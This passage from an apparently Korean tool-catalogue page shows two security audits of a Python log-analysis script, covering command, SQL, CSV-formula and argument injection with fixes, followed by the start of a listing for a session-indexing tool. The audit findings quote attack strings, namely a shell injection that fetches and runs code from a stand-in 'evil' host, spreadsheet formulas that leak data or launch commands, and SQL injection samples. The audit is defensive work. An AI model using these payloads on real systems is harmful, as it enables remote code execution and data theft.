+<li><strong>공격 경로</strong>: <code>ip</code>는 로그에서 온 값이고, 로그에는 공격자가 통제하는 문자열(로그인 시도 사용자명, 헤더 등)이 섞인다. 예를 들어 <code>ip=1.1.1.1;curl${IFS}evil.sh|sh</code>처럼 공백 없이 셸 메타문자(<code>;</code>, <code>|</code>, <code>$()</code>, <code>`</code>)를 넣으면 <code>shell=True</code>가 그대로 실행한다. 공격자는 로그 한 줄만 남기면 된다.</li>
+<li><strong>영향</strong>: 분석 서버에서 임의 명령이 실행된다(RCE). 로그 서버 장악, 자격증명 탈취, 내부망 이동으로 이어질 수 있다.</li>
+<li><strong>수정안</strong>: <code>shell=True</code>를 제거하고 리스트 인자로 호출한다. <code>ipaddress</code>로 IP를 엄격히 검증하고, 타임아웃을 지정한다.</li>
+</ul>
+<h2>V2. SQL 인젝션 (High)</h2>
+<ul>
+<li><strong>위치</strong>: <code>"INSERT INTO fails VALUES ('%s','%s','%s')" % (ip, user, line)</code></li>
+<li><strong>공격 경로</strong>: <code>user</code>나 <code>line</code> 전체(원본 로그 줄)에 작은따옴표를 넣어 쿼리를 깨뜨린다. 예: <code>user=x','y',(SELECT ...))--</code>. <code>sqlite3.execute</code>는 다중 구문을 막지만, 값 조작과 서브쿼리 삽입은 가능하다.</li>
+<li><strong>영향</strong>: 위조 레코드 삽입, 서브쿼리로 다른 테이블 데이터를 <code>fails</code>에 복사해 유출, 문법 오류로 저장 실패(탐지 회피), 감사 데이터 무결성 훼손.</li>
+<li><strong>수정안</strong>: 파라미터 바인딩(<code>?</code>)을 사용하고 컬럼명을 명시한다.</li>
+</ul>
+<h2>V3. CSV 인젝션 (Medium)</h2>
+<ul>
+<li><strong>위치</strong>: <code>w.writerow(r)</code> (주석대로 user 필드가 로그 원문)</li>
+<li><strong>공격 경로</strong>: 사용자명을 <code>=HYPERLINK("http://evil/?"&amp;A1,"click")</code>, <code>=cmd|' /C calc'!A0</code>처럼 만든다. 분석가가 CSV를 Excel/LibreOffice로 열면 수식이 실행된다.</li>
+<li><strong>영향</strong>: 분석가 PC에서 데이터 유출, 피싱 링크 노출, 설정에 따라 코드 실행.</li>
+<li><strong>수정안</strong>: 셀이 <code>= + - @ \t \r</code>로 시작하면 앞에 <code>'</code>를 붙여 무력화한다.</li>
+</ul>
+<h2>V4. whois 옵션 인젝션 / 입력 미검증 (Medium)</h2>
+<ul>
+<li><strong>위치</strong>: <code>lookup_ip(parts['ip'])</code></li>
+<li><strong>공격 경로</strong>: 셸을 제거해도 <code>ip=-h</code>처럼 <code>-</code>로 시작하는 값은 whois 옵션으로 해석된다. 공격자가 <code>-h evil.com</code> 같은 값으로 임의 서버에 질의하게 만들 수 있다. (공백은 파싱에서 분리되므로 실제로는 제한적이지만, 검증이 없다는 점이 문제다.)</li>
+<li><strong>영향</strong>: 내부 정보가 외부 서버로 질의되고(SSRF 유사), 오동작이나 응답 위조가 발생한다.</li>
+<li><strong>수정안</strong>: <code>ipaddress.ip_address()</code>로 검증하고 <code>--</code>로 옵션 종료를 명시한다.</li>
+</ul>
+<h2>V5. 파싱 오류 DoS 및 필드 스푸핑 (Medium)</h2>
+<ul>
+<li><strong>위치</strong>: <code>dict(p.split('=') for p in line.split()[2:] if '=' in p)</code>, <code>parts['ip']</code>, <code>parts['user']</code></li>
+<li><strong>공격 경로</strong>:</li>
+<li><code>a=b=c</code>처럼 <code>=</code>가 둘 이상인 토큰이 있으면 <code>ValueError</code>가 발생한다.</li>
+<li><code>ip</code>나 <code>user</code> 키가 없으면 <code>KeyError</code>가 발생한다.</li>
+<li><code>check_output</code>은 whois가 비정상 종료(rc≠0)하면 예외를 던진다.</li>
+<li>사용자명에 <code>ip=1.2.3.4</code>를 넣으면 뒤에 오는 값이 앞의 값을 덮어써서 출처 IP가 위조된다.</li>
+<li><strong>영향</strong>: 예외 하나로 전체 분석이 중단되어(공격자가 악성 줄 하나로 이후 로그 분석을 막는다) 탐지가 회피된다. 위조된 IP로 잘못된 차단이나 귀속이 이뤄진다.</li>
+<li><strong>수정안</strong>: <code>partition</code>으로 파싱하고, 허용 키만 받으며, 중복 키는 첫 값을 유지하거나 거부한다. 줄 단위 <code>try/except</code>로 격리한다. 사용자명에 공백이 들어갈 수 있는 형식이라면 로그 포맷 자체를 구조화(JSON 등)해야 한다.</li>
+</ul>
+<h2>V6. 타임아웃·리소스 관리 부재 (Low)</h2>
+<ul>
+<li><strong>위치</strong>: <code>check_output</code>(timeout 없음), <code>open(sys.argv[1])</code> 미종료, 줄마다 <code>sqlite3.connect</code>, 결과 <code>info</code> 미사용</li>
+<li><strong>공격 경로</strong>: 로그를 대량으로 생성하면 줄마다 whois 외부 질의가 발생한다(증폭). whois가 응답하지 않으면 영구 대기한다. 또한 IP 질의량 때문에 whois 서버에서 차단당한다.</li>
+<li><strong>영향</strong>: 서비스 거부, 파일/DB 핸들 누수, 외부 질의 차단.</li>
+<li><strong>수정안</strong>: <code>timeout=</code>을 지정하고, <code>with</code> 문으로 파일과 DB를 관리하며, 연결을 재사용한다. IP별 캐시와 레이트 리밋을 두고 사용하지 않는 whois 호출은 제거한다.</li>
+</ul>
+<h2>V7. 원본 로그 평문 저장 및 파일 처리 (Low)</h2>
+<ul>
+<li><strong>위치</strong>: <code>save(..., line)</code>, <code>'fails.db'</code> 상대경로, <code>open(path, 'w')</code></li>
+<li><strong>공격 경로/영향</strong>:</li>
+<li>실패 로그인 줄에는 사용자가 비밀번호를 사용자명 칸에 잘못 입력한 값 등 민감정보가 있을 수 있고, 이것이 기본 권한의 DB에 평문으로 남는다.</li>
+<li>상대경로 DB는 CWD에 따라 다른 파일이 생기거나 공격자가 심어둔 DB/심볼릭 링크를 사용할 수 있다.</li>
+<li>인코딩 미지정이라 비UTF-8 바이트가 들어오면 예외가 난다.</li>
+<li><strong>수정안</strong>: 절대경로와 제한된 권한(<code>0600</code>)을 쓰고, 원본 줄 저장을 최소화하거나 마스킹한다. <code>encoding='utf-8', errors='replace'</code>를 지정한다.</li>
+</ul>
+<hr />
+<h2>수정 코드 예시</h2>
+<pre><code class="language-python">import csv, ipaddress, logging, os, re, sqlite3, subprocess, sys
+
+DB_PATH = os.path.abspath(&quot;fails.db&quot;)
+USER_RE = re.compile(r&quot;^[\w.\-@$]{1,64}$&quot;)
+ALLOWED = {&quot;ip&quot;, &quot;user&quot;}
+
+def lookup_ip(ip: str) -&gt; str:
+    addr = ipaddress.ip_address(ip)              # 검증 (ValueError)
+    r = subprocess.run([&quot;whois&quot;, &quot;--&quot;, str(addr)],
+                       capture_output=True, text=True,
+                       timeout=10, check=False)
+    return r.stdout
+
+def parse(line: str) -&gt; dict:
+    fields = {}
+    for tok in line.split()[2:]:
+        k, sep, v = tok.partition(&quot;=&quot;)
+        if sep and k in ALLOWED and k not in fields:   # 중복 키 덮어쓰기 방지
+            fields[k] = v
+    return fields
+
+def save(con, ip, user, line):
+    con.execute(&quot;INSERT INTO fails (ip, user, line) VALUES (?,?,?)&quot;,
+                (ip, user, line))
+
+def safe_cell(v):
+    s = str(v)
+    return &quot;'&quot; + s if s[:1] in (&quot;=&quot;, &quot;+&quot;, &quot;-&quot;, &quot;@&quot;, &quot;\t&quot;, &quot;\r&quot;) else s
+
+def report(path, rows):
+    with open(path, &quot;w&quot;, newline=&quot;&quot;, encoding=&quot;utf-8&quot;) as f:
+        w = csv.writer(f)
+        for r in rows:
+            w.writerow([safe_cell(c) for c in r])
+
+def main():
+    con = sqlite3.connect(DB_PATH)
+    try:
+        with open(sys.argv[1], encoding=&quot;utf-8&quot;, errors=&quot;replace&quot;) as fh:
+            for n, line in enumerate(fh, 1):
+                try:
+                    p = parse(line)
+                    ip, user = p[&quot;ip&quot;], p[&quot;user&quot;]
+                    ipaddress.ip_address(ip)
+                    if not USER_RE.match(user):
+                        raise ValueError(&quot;invalid user&quot;)
+                    save(con, ip, user, line.rstrip(&quot;\n&quot;))
+                except (KeyError, ValueError, subprocess.SubprocessError) as e:
+                    logging.warning(&quot;line %d skipped: %s&quot;, n, e)
+        con.commit()
+    finally:
+        con.close()
+
+if __name__ == &quot;__main__&quot;:
+    main()
+</code></pre>
+<p><code>lookup_ip</code>는 결과를 쓰지 않아 <code>main</code>에서 제거했다. 필요하면 IP별 캐시와 레이트 리밋을 붙여서 호출한다.</p>
+<hr />
+<h2>JSON 출력</h2>
+<pre><code class="language-json">[
+  {
+    &quot;id&quot;: &quot;V1&quot;,
+    &quot;title&quot;: &quot;OS Command Injection&quot;,
+    &quot;cwe&quot;: &quot;CWE-78&quot;,
+    &quot;location&quot;: &quot;lookup_ip(): subprocess.check_output(\&quot;whois \&quot; + ip, shell=True)&quot;,
+    &quot;attack_path&quot;: &quot;로그의 ip 필드에 셸 메타문자(;, |, $(), `)를 삽입(예: ip=1.1.1.1;curl${IFS}evil.sh|sh)하면 shell=True 때문에 그대로 실행됨&quot;,
+    &quot;impact&quot;: &quot;분석 서버에서 임의 명령 실행(RCE), 서버 장악 및 내부망 이동&quot;,
+    &quot;fix&quot;: &quot;shell=True 제거, 리스트 인자 사용, ipaddress.ip_address()로 검증, timeout 지정&quot;,
+    &quot;severity&quot;: &quot;Critical&quot;
+  },
+  {
+    &quot;id&quot;: &quot;V2&quot;,
+    &quot;title&quot;: &quot;SQL Injection&quot;,
+    &quot;cwe&quot;: &quot;CWE-89&quot;,
+    &quot;location&quot;: &quot;save(): \&quot;INSERT INTO fails VALUES ('%s','%s','%s')\&quot; % (ip, user, line)&quot;,
+    &quot;attack_path&quot;: &quot;user 또는 line에 작은따옴표와 서브쿼리를 삽입해 쿼리 구조를 변경&quot;,
+    &quot;impact&quot;: &quot;위조 레코드 삽입, 다른 테이블 데이터 유출(서브쿼리 복사), 저장 실패를 이용한 탐지 회피, 감사 데이터 무결성 훼손&quot;,
+    &quot;fix&quot;: &quot;파라미터 바인딩 con.execute('INSERT INTO fails (ip,user,line) VALUES (?,?,?)', (...)) 사용 및 컬럼명 명시&quot;,
+    &quot;severity&quot;: &quot;High&quot;
+  },
+  {
+    &quot;id&quot;: &quot;V3&quot;,
+    &quot;title&quot;: &quot;CSV/Formula Injection&quot;,
+    &quot;cwe&quot;: &quot;CWE-1236&quot;,
+    &quot;location&quot;: &quot;report(): w.writerow(r) (user 필드가 로그 원문)&quot;,
+    &quot;attack_path&quot;: &quot;사용자명을 =HYPERLINK(...) 또는 =cmd|' /C calc'!A0 형태로 만들고, 분석가가 CSV를 스프레드시트로 열 때 수식이 실행됨&quot;,
+    &quot;impact&quot;: &quot;분석가 PC에서 데이터 유출, 피싱, 설정에 따라 코드 실행&quot;,
+    &quot;fix&quot;: &quot;셀이 = + - @ \\t \\r 로 시작하면 앞에 ' 를 붙이는 sanitizer 적용, 입력 형식 검증&quot;,
+    &quot;severity&quot;: &quot;Medium&quot;
+  },
+  {
+    &quot;id&quot;: &quot;V4&quot;,
+    &quot;title&quot;: &quot;Argument Injection / Missing Input Validation&quot;,
+    &quot;cwe&quot;: &quot;CWE-88&quot;,
+    &quot;location&quot;: &quot;lookup_ip(parts['ip']) / main()&quot;,
+    &quot;attack_path&quot;: &quot;ip 값이 '-'로 시작하면 whois 옵션으로 해석되어(예: -h 로 임의 서버 지정) 외부 서버로 질의가 유도됨&quot;,
+    &quot;impact&quot;: &quot;의도하지 않은 외부 질의, 응답 위조, 정보 노출(SSRF 유사)&quot;,
+    &quot;fix&quot;: &quot;ipaddress 모듈로 IP 형식 검증, 'whois -- &lt;ip&gt;'로 옵션 종료 명시&quot;,
+    &quot;severity&quot;: &quot;Medium&quot;
+  },
+  {
+    &quot;id&quot;: &quot;V5&quot;,
+    &quot;title&quot;: &quot;Unsafe Log Parsing: DoS and Field Spoofing&quot;,
+    &quot;cwe&quot;: &quot;CWE-20&quot;,
+    &quot;location&quot;: &quot;main(): dict(p.split('=') for p in line.split()[2:] if '=' in p); parts['ip']; parts['user']&quot;,
+    &quot;attack_path&quot;: &quot;'a=b=c' 토큰으로 ValueError, ip/user 키 누락으로 KeyError, whois 비정상 종료로 CalledProcessError를 유발해 프로세스를 중단시킴. 사용자명에 ' ip=1.2.3.4'를 넣어 출처 IP를 덮어씀&quot;,
+    &quot;impact&quot;: &quot;악성 로그 한 줄로 전체 분석 중단(탐지 회피), 위조된 IP로 오탐/오귀속&quot;,
+    &quot;fix&quot;: &quot;str.partition으로 파싱, 허용 키 화이트리스트, 중복 키 무시/거부, 줄 단위 try/except, 구조화된 로그 포맷 사용&quot;,
+    &quot;severity&quot;: &quot;Medium&quot;
+  },
+  {
+    &quot;id&quot;: &quot;V6&quot;,
+    &quot;title&quot;: &quot;Missing Timeouts and Resource Management&quot;,
+    &quot;cwe&quot;: &quot;CWE-400&quot;,
+    &quot;location&quot;: &quot;lookup_ip() (timeout 없음), main() (open 미종료, 줄마다 sqlite3.connect), info 미사용&quot;,
+    &quot;attack_path&quot;: &quot;대량의 로그 줄로 줄마다 whois 외부 질의를 유발(증폭)하거나, 응답 없는 whois로 무기한 대기시킴&quot;,
+    &quot;impact&quot;: &quot;서비스 거부, 파일/DB 핸들 누수, whois 서버의 질의 차단&quot;,
+    &quot;fix&quot;: &quot;subprocess timeout 지정, with 문으로 파일/DB 관리, 연결 재사용, IP별 캐시 및 레이트 리밋, 불필요한 호출 제거&quot;,
+    &quot;severity&quot;: &quot;Low&quot;
+  },
+  {
+    &quot;id&quot;: &quot;V7&quot;,
+    &quot;title&quot;: &quot;Sensitive Data Storage and Weak File Handling&quot;,
+    &quot;cwe&quot;: &quot;CWE-312&quot;,
+    &quot;location&quot;: &quot;save(..., line), 'fails.db' 상대경로, open(path,'w'), 인코딩 미지정&quot;,
+    &quot;attack_path&quot;: &quot;사용자명 칸에 입력된 비밀번호 등 민감정보가 포함된 원본 줄이 기본 권한 DB에 평문 저장됨. 상대경로/심볼릭 링크 하이재킹 가능. 비UTF-8 입력으로 예외 발생&quot;,
+    &quot;impact&quot;: &quot;민감정보 노출, 의도치 않은 파일 사용/덮어쓰기, 처리 중단&quot;,
+    &quot;fix&quot;: &quot;절대경로와 0600 권한 사용, 원본 줄 최소화 또는 마스킹, encoding='utf-8', errors='replace' 지정&quot;,
+    &quot;severity&quot;: &quot;Low&quot;
+  }
+]
+</code></pre></div><div class='col'><h4>스킬 적용</h4><h1>보안 감사 결과</h1>
+<p>소스 코드를 읽어서 분석했고 코드는 실행하지 않았다. 전제는 이 스크립트가 처리하는 로그의 <code>ip=</code>, <code>user=</code> 값을 외부 공격자가 어느 정도 조작할 수 있다는 것이다. 로그인 실패 로그에서는 사용자명이 대개 공격자가 고른 값이다. 아래 취약점 5개는 모두 소스상 확실하며, 영향 범위만 로그 유입 경로에 따라 달라진다.</p>
+<h2>요약</h2>
+<table>
+<thead>
+<tr>
+<th>#</th>
+<th>취약점</th>
+<th>심각도</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>1</td>
+<td><code>whois</code> 호출의 OS 명령 주입 (CWE-78)</td>
+<td><strong>Critical</strong></td>
+</tr>
+<tr>
+<td>2</td>
+<td>SQLite INSERT의 SQL 주입 (CWE-89)</td>
+<td><strong>Medium</strong></td>
+</tr>
+<tr>
+<td>3</td>
+<td>CSV 수식 주입 (CWE-1236)</td>
+<td><strong>Medium</strong></td>
+</tr>
+<tr>
+<td>4</td>
+<td>로그 파싱 오류로 분석 중단, 필드 위조 (CWE-20, CWE-755, CWE-117)</td>
+<td><strong>Medium</strong></td>
+</tr>
+<tr>
+<td>5</td>
+<td>검증 없는 whois 질의와 타임아웃 부재 (CWE-400, CWE-918 유사)</td>
+<td><strong>Low</strong></td>
+</tr>
+</tbody>
+</table>
+<h2>1. OS 명령 주입: Critical</h2>
+<ul>
+<li><strong>위치</strong>: <code>lookup_ip()</code>의 <code>subprocess.check_output("whois " + ip, shell=True)</code>. 값은 <code>main()</code>의 <code>parts['ip']</code>에서 온다.</li>
+<li><strong>공격 경로</strong>: 로그의 <code>ip=</code> 값이 그대로 셸 명령 문자열에 이어 붙는다. 공백은 <code>line.split()</code>에서 잘리지만 <code>;</code>, <code>$(...)</code>, <code>`...`</code>, <code>${IFS}</code>로 우회할 수 있다.</li>
+<li>안전한 재현 예: <code>... ip=1.1.1.1;id user=a</code>. 실행되는 명령은 <code>whois 1.1.1.1;id</code>이다.</li>
+<li>실제 공격 예: <code>ip=1.1.1.1;curl${IFS}evil.example/x|sh</code></li>
+<li><code>parts['user']</code>를 읽기 전에 <code>lookup_ip</code>가 먼저 실행되므로 <code>user</code> 필드가 없어도 주입은 성공한다.</li>
+<li><strong>영향</strong>: 분석 스크립트를 실행하는 계정 권한으로 임의 명령이 실행된다. 로그 서버나 SIEM 호스트는 보통 권한이 높고 다른 시스템의 로그와 자격 증명이 모여 있어 피해가 크다.</li>
+<li><strong>수정안</strong>: 셸을 쓰지 않고 인자 리스트로 호출하며, 호출 전에 IP 형식을 검증한다. 검증된 IP는 <code>-</code>로 시작할 수 없어 인자 주입도 함께 막힌다.
+  <code>python
+  import ipaddress
+  def lookup_ip(ip):
+      ip = str(ipaddress.ip_address(ip))   # 형식 아니면 ValueError
+      return subprocess.run(["whois", ip], capture_output=True,
+                            text=True, timeout=10, check=False).stdout</code></li>
+</ul>
+<h2>2. SQL 주입: Medium</h2>
+<ul>
+<li><strong>위치</strong>: <code>save()</code>의 <code>"INSERT INTO fails VALUES ('%s','%s','%s')" % (ip, user, line)</code>. 세 값 모두 로그에서 온다. <code>line</code>은 원본 줄 전체다.</li>
+<li><strong>공격 경로</strong>: 로그 줄에 작은따옴표가 있으면 구문이 깨지거나 값이 바뀐다.</li>
+<li>예: <code>user=x'||(SELECT/**/sqlite_version())||'</code></li>
+<li>sqlite3의 <code>execute</code>는 문장 하나만 실행하므로 stacked query(여러 문장 연속 실행)는 불가능하다. 그래서 Critical이 아닌 Medium으로 평가했다.</li>
+<li><strong>영향</strong>:</li>
+<li><strong>무결성</strong>: 보안 로그를 저장하는 테이블에 위조 값이 들어가거나, 서브쿼리로 읽은 다른 테이블 내용이 행에 섞여 들어간다.</li>
+<li><strong>감사 추적 회피</strong>: 따옴표가 든 줄은 <code>OperationalError</code>로 프로세스를 종료시킨다. 공격자가 자기 시도를 기록에서 빠지게 하거나 분석 자체를 멈출 수 있다.</li>
+<li><strong>수정안</strong>: 파라미터 바인딩을 쓰고, 컬럼을 명시하며, 연결은 한 번만 열고 닫는다.
+  <code>python
+  con.execute("INSERT INTO fails(ip,user,line) VALUES (?,?,?)", (ip, user, line))</code></li>
+</ul>
+<h2>3. CSV 수식 주입: Medium</h2>
+<ul>
+<li><strong>위치</strong>: <code>report()</code>의 <code>w.writerow(r)</code>. 코드 주석대로 <code>user</code>가 로그 원문 그대로 들어간다. 현재 <code>main()</code>은 <code>report</code>를 호출하지 않지만 함수가 노출되어 있다.</li>
+<li><strong>공격 경로</strong>: 공격자가 로그인 시도에서 사용자명을 <code>=HYPERLINK("http://evil/?"&amp;A1,"click")</code>, <code>=cmd|' /C calc'!A0</code>, <code>@SUM(...)</code> 같은 값으로 보낸다. 분석가가 CSV를 Excel이나 LibreOffice로 열면 수식으로 해석된다.</li>
+<li><strong>영향</strong>: 데이터 유출(같은 시트 내용을 외부 URL로 전송)이나 DDE 기반 코드 실행 시도가 가능하다. 대상은 보안 분석가다. 최신 Office는 경고를 띄우지만 사용자가 승인하면 실행된다.</li>
+<li><strong>수정안</strong>: 문자열 셀이 <code>= + - @ \t \r</code>로 시작하면 앞에 <code>'</code>를 붙인다.
+  <code>python
+  def safe(v):
+      v = str(v)
+      return "'" + v if v[:1] in ("=", "+", "-", "@", "\t", "\r") else v
+  w.writerow([safe(c) for c in r])</code></li>
+</ul>
+<h2>4. 파싱 취약으로 분석 중단 및 필드 위조: Medium</h2>
+<ul>
+<li><strong>위치</strong>: <code>main()</code>의 <code>dict(p.split('=') for p in line.split()[2:] if '=' in p)</code>와 <code>parts['ip']</code>, <code>parts['user']</code>.</li>
+<li><strong>공격 경로</strong>:</li>
+<li>값에 <code>=</code>가 하나 더 있으면(<code>user=a=b</code>) <code>ValueError</code>가 난다. <code>ip</code>나 <code>user</code> 키가 없으면 <code>KeyError</code>가 난다. 예외 처리가 없어 줄 하나로 스크립트 전체가 중단된다.</li>
+<li>공백이 든 사용자명으로 <code>user=x ip=8.8.8.8</code>처럼 가짜 키를 삽입하면, 같은 키는 뒤의 값이 앞의 값을 덮어쓰므로 공격자가 IP 귀속을 위조할 수 있다.</li>
+<li><strong>영향</strong>: 공격 흔적이 담긴 로그가 분석되지 않는 분석 회피(가용성)와, 다른 IP에 책임을 돌리는 오귀속이 가능하다.</li>
+<li><strong>수정안</strong>:</li>
+<li><code>split('=', 1)</code>을 쓴다.</li>
+<li>줄 단위 <code>try/except</code>로 잘못된 줄은 건너뛰고 경고를 남긴다.</li>
+<li>필수 키를 검증하고, <code>ip</code>는 <code>ipaddress</code>로 검증한다.</li>
+<li>가능하면 로그 쪽에서 값을 인용하거나 이스케이프하는 구조화 포맷(JSON 등)을 쓴다.</li>
+</ul>
+<h2>5. 검증 없는 whois 질의와 타임아웃 부재: Low</h2>
+<ul>
+<li><strong>위치</strong>: <code>lookup_ip()</code>와 <code>main()</code> 루프. 결과 <code>info</code>는 쓰이지도 않는다.</li>
+<li><strong>공격 경로</strong>: <code>ip</code> 자리에 호스트명이나 임의 문자열을 넣으면 whois 서버로 그대로 전달된다. 조회 대상을 공격자가 고르게 되고, 타임아웃과 캐시가 없어 줄마다 외부 호출이 일어난다. 대량의 줄이나 느린 응답으로 처리가 지연된다.</li>
+<li><strong>영향</strong>: 분석 지연(DoS), 내부 분석 활동의 외부 노출. 1번을 고치면 많이 완화된다.</li>
+<li><strong>수정안</strong>: <code>ipaddress</code>로 검증하고 사설 및 예약 대역은 조회하지 않는다. <code>timeout</code>을 걸고, 결과는 IP별로 캐시하며(<code>functools.lru_cache</code>), 쓰지 않는 조회는 제거한다.</li>
+</ul>
+<h2>부수적 사항 (취약점 아님)</h2>
+<ul>
+<li><code>open(sys.argv[1])</code>을 닫지 않는다. <code>with</code>와 <code>encoding</code>을 지정하는 것이 좋다.</li>
+<li><code>fails.db</code>는 현재 작업 디렉터리 기준 상대 경로이고 스키마도 없다. 고정 경로, 적절한 파일 권한(0600), <code>CREATE TABLE</code>이 필요하다.</li>
+<li><code>main()</code>이 import 시 바로 실행된다. <code>if __name__ == "__main__":</code> 가드를 쓴다.</li>
+</ul>
+<h2>JSON 출력</h2>
+<pre><code class="language-json">[
+  {
+    &quot;id&quot;: &quot;SA-001&quot;,
+    &quot;title&quot;: &quot;whois 호출의 OS 명령 주입&quot;,
+    &quot;cwe&quot;: &quot;CWE-78&quot;,
+    &quot;severity&quot;: &quot;critical&quot;,
+    &quot;location&quot;: &quot;lookup_ip(): subprocess.check_output(\&quot;whois \&quot; + ip, shell=True); 입력원: main() parts['ip']&quot;,
+    &quot;attack_path&quot;: &quot;로그의 ip= 값에 ;, $(), 백틱, ${IFS}를 넣으면 shell=True 때문에 셸이 해석한다. 예: ip=1.1.1.1;id (실제 공격: ip=1.1.1.1;curl${IFS}evil.example/x|sh). user 필드가 없어도 lookup_ip가 먼저 실행되어 성공한다.&quot;,
+    &quot;impact&quot;: &quot;스크립트 실행 계정 권한으로 임의 명령 실행. 로그 서버/SIEM 호스트의 권한과 자격 증명 탈취 가능.&quot;,
+    &quot;fix&quot;: &quot;shell=False와 인자 리스트 사용, ipaddress.ip_address()로 사전 검증, timeout 지정. subprocess.run([\&quot;whois\&quot;, ip], capture_output=True, text=True, timeout=10)&quot;
+  },
+  {
+    &quot;id&quot;: &quot;SA-002&quot;,
+    &quot;title&quot;: &quot;SQLite INSERT의 SQL 주입&quot;,
+    &quot;cwe&quot;: &quot;CWE-89&quot;,
+    &quot;severity&quot;: &quot;medium&quot;,
+    &quot;location&quot;: &quot;save(): con.execute(\&quot;INSERT INTO fails VALUES ('%s','%s','%s')\&quot; % (ip, user, line))&quot;,
+    &quot;attack_path&quot;: &quot;ip, user, 원본 line에 작은따옴표를 포함시켜 구문을 깨거나 값을 조작한다. 예: user=x'||(SELECT/**/sqlite_version())||'. sqlite3.execute는 단일 문장만 실행하므로 stacked query는 불가능하다.&quot;,
+    &quot;impact&quot;: &quot;보안 로그 테이블 무결성 훼손(위조 값 삽입, 서브쿼리 결과 기록), 따옴표 포함 줄로 OperationalError를 일으켜 기록과 분석 중단(감사 추적 회피).&quot;,
+    &quot;fix&quot;: &quot;파라미터 바인딩 con.execute(\&quot;INSERT INTO fails(ip,user,line) VALUES (?,?,?)\&quot;, (ip,user,line)), 컬럼 명시, 연결 닫기, 스키마 사전 생성.&quot;
+  },
+  {
+    &quot;id&quot;: &quot;SA-003&quot;,
+    &quot;title&quot;: &quot;CSV 수식 주입&quot;,
+    &quot;cwe&quot;: &quot;CWE-1236&quot;,
+    &quot;severity&quot;: &quot;medium&quot;,
+    &quot;location&quot;: &quot;report(): w.writerow(r) (user 필드가 로그 원문 그대로 기록됨; 현재 main()은 미호출)&quot;,
+    &quot;attack_path&quot;: &quot;공격자가 사용자명을 =HYPERLINK(...), =cmd|'/C calc'!A0, @SUM(...) 등으로 로그인 시도에 보낸다. 분석가가 결과 CSV를 Excel/LibreOffice로 열면 수식으로 실행된다.&quot;,
+    &quot;impact&quot;: &quot;같은 시트 데이터의 외부 유출, DDE 기반 명령 실행 시도. 대상은 보안 분석가.&quot;,
+    &quot;fix&quot;: &quot;문자열 셀이 = + - @ 탭 CR로 시작하면 앞에 ' 를 붙이는 이스케이프 함수를 모든 셀에 적용.&quot;
+  },
+  {
+    &quot;id&quot;: &quot;SA-004&quot;,
+    &quot;title&quot;: &quot;로그 파싱 오류로 인한 분석 중단 및 필드 위조&quot;,
+    &quot;cwe&quot;: &quot;CWE-20 / CWE-755 / CWE-117&quot;,
+    &quot;severity&quot;: &quot;medium&quot;,
+    &quot;location&quot;: &quot;main(): dict(p.split('=') for p in line.split()[2:] if '=' in p), parts['ip'], parts['user']&quot;,
+    &quot;attack_path&quot;: &quot;값에 '='가 추가로 있거나(user=a=b) 필수 키가 없으면 ValueError/KeyError로 전체 처리가 중단된다. 공백이 있는 사용자명으로 'ip=8.8.8.8' 같은 가짜 키를 삽입하면 dict에서 뒤의 값이 앞의 값을 덮어써 IP를 위조할 수 있다.&quot;,
+    &quot;impact&quot;: &quot;악성 줄 하나로 이후 로그 분석을 막는 분석 회피(가용성), 다른 IP로의 오귀속.&quot;,
+    &quot;fix&quot;: &quot;split('=', 1), 줄 단위 try/except 후 건너뛰고 경고, 필수 키와 ip 형식 검증, 가능하면 JSON 등 구조화 로그 포맷 사용.&quot;
+  },
+  {
+    &quot;id&quot;: &quot;SA-005&quot;,
+    &quot;title&quot;: &quot;검증 없는 whois 질의와 타임아웃/캐시 부재&quot;,
+    &quot;cwe&quot;: &quot;CWE-400&quot;,
+    &quot;severity&quot;: &quot;low&quot;,
+    &quot;location&quot;: &quot;lookup_ip() 및 main() 루프 (결과 info 미사용)&quot;,
+    &quot;attack_path&quot;: &quot;ip 자리에 호스트명이나 임의 문자열을 넣으면 whois 서버로 그대로 질의된다. 줄마다 외부 호출이 일어나고 타임아웃이 없어 느린 응답이나 대량 줄로 처리가 지연된다.&quot;,
+    &quot;impact&quot;: &quot;분석 지연(DoS), 조회 대상의 공격자 선택, 내부 분석 활동의 외부 노출.&quot;,
+    &quot;fix&quot;: &quot;ipaddress 검증 후 사설/예약 대역 제외, timeout 설정, IP별 캐시(lru_cache), 사용하지 않는 조회 제거.&quot;
+  }
+]
+</code></pre>
+<p>가장 먼저 고칠 것은 1번(명령 주입)이다. 2번은 한 줄 수정으로 끝나고, 4번도 1번의 <code>ipaddress</code> 검증을 넣을 때 같이 처리하면 된다.</p></div></div></details><p class='src'><a href='https://github.com/cloudflare/security-audit-skill'>https://github.com/cloudflare/security-audit-skill</a></p></div></section><section class='detail' id='d5' role='dialog' aria-modal='true' aria-labelledby='h5'><div class='sheet'><a class='back' href='#top'>← 목록으로</a><div class='dh'><div><div class='kind'>5위 · CLI · Go</div><h2 id='h5'>deja-vu<span class='own'>vshulcz</span></h2><div class='met'><span title='GitHub 스타'><svg viewBox='0 0 24 24'><path d='M12 3.5l2.6 5.3 5.9.9-4.3 4.1 1 5.8L12 16.9l-5.2 2.7 1-5.8-4.3-4.1 5.9-.9z'/></svg><b>1.9k</b></span><span class='wk' title='이번 주 늘어난 스타'>+147 이번 주</span></div></div><button class='pin' data-name='vshulcz/deja-vu' data-kw='[&quot;deja&quot;, &quot;disk&quot;, &quot;indexes&quot;, &quot;logs&quot;, &quot;mcp&quot;, &quot;memory&quot;, &quot;schema&quot;, &quot;search&quot;, &quot;session&quot;, &quot;sub-ms&quot;, &quot;token&quot;, &quot;zero-cloud&quot;]' aria-pressed='false' title='핀: 이 주제를 더 보기'><svg viewBox='0 0 24 24'><path d='M9 3h6l-1 6 3 3v2H7v-2l3-3z'/><path d='M12 14v7'/></svg></button></div><p class='lead'>Go 단일 바이너리로 ~/.claude, ~/.codex 등의 세션 기록을 제자리에서 인덱싱해 CLI, TUI, MCP 서버, 훅으로 제공한다. LLM 호출 0회, 비용 $0이며 Claude Code, Codex, Gemini CLI 등 55개 에이전트를 지원한다.</p><h3 class='sh'>상세 기능</h3><ul class='feat'><li>설치 직후부터 과거 세션 기록 검색</li><li>/compact 뒤 복구 패킷 주입</li><li>deja handoff로 에이전트 간 목표·결정·파일·검사·남은 일 전달</li><li>deja restore/blame으로 커밋 전 덮어쓴 편집 복구와 라인 출처 추적</li><li>SSH 암호화 세션 동기화</li><li>색인 시 자격증명 제거</li></ul><div class='apply' data-name='vshulcz/deja-vu'><button class='go'>적용</button><button class='undo' hidden>되돌리기</button><span class='how'></span></div><h3 